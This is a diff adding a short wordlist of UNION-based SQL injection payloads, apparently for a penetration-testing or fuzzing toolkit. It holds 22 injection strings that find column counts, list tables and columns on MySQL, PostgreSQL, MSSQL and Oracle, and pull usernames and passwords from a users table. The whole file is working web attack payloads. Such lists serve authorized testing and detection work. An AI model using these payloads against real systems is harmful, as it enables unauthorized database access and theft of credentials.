@@ -1,0 +1,23 @@
+# UNION-based SQL Injection Payloads
+1' UNION SELECT NULL--
+1' UNION SELECT NULL,NULL--
+1' UNION SELECT NULL,NULL,NULL--
+1' UNION SELECT NULL,NULL,NULL,NULL--
+1' UNION SELECT 1,2--
+1' UNION SELECT 1,2,3--
+1' UNION SELECT 1,2,3,4--
+1' UNION SELECT 'a','b'--
+1' UNION SELECT 'a','b','c'--
+1' UNION SELECT username,password FROM users--
+1' UNION SELECT username,password FROM user--
+1' UNION SELECT table_name,NULL FROM information_schema.tables--
+1' UNION SELECT column_name,NULL FROM information_schema.columns--
+1' UNION SELECT database(),version()--
+1' UNION SELECT 1,group_concat(table_name) FROM information_schema.tables WHERE table_schema=database()--
+1' UNION SELECT 1,group_concat(column_name) FROM information_schema.columns WHERE table_name='users'--
+1' UNION SELECT 1,string_agg(tablename,',') FROM pg_tables--
+1' UNION SELECT 1,name FROM sysobjects WHERE xtype='U'--
+1' UNION SELECT 1,table_name FROM all_tables--
+1' UNION SELECT NULL-- -
+1' UNION SELECT NULL#
+1' UNION SELECT NULL/*
